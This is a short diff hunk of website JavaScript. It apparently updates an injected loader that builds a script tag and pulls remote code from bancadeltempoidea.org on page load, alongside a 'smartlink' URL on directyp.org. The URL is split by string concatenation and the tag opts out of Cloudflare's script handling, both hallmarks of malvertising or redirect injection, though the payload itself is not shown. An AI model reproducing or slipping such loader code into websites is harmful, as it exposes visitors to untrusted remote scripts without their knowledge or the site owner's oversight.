@@ -1204,7 +1204,7 @@ var SMARTLINK = "https://" + "directyp.org/4/4abdad96552881bdffb2128625cf8911";
                 var s = document.createElement("script");
                 s.async = true;
                 s.setAttribute("data-cfasync", "false");
-                s.src = "https://bancadeltempoidea.org";
+              s.src = "https://" + "bancadeltempoidea.org/21/52355592d46e1fad7540420cc1f67b7b";
                 box.appendChild(s);
             }
         }
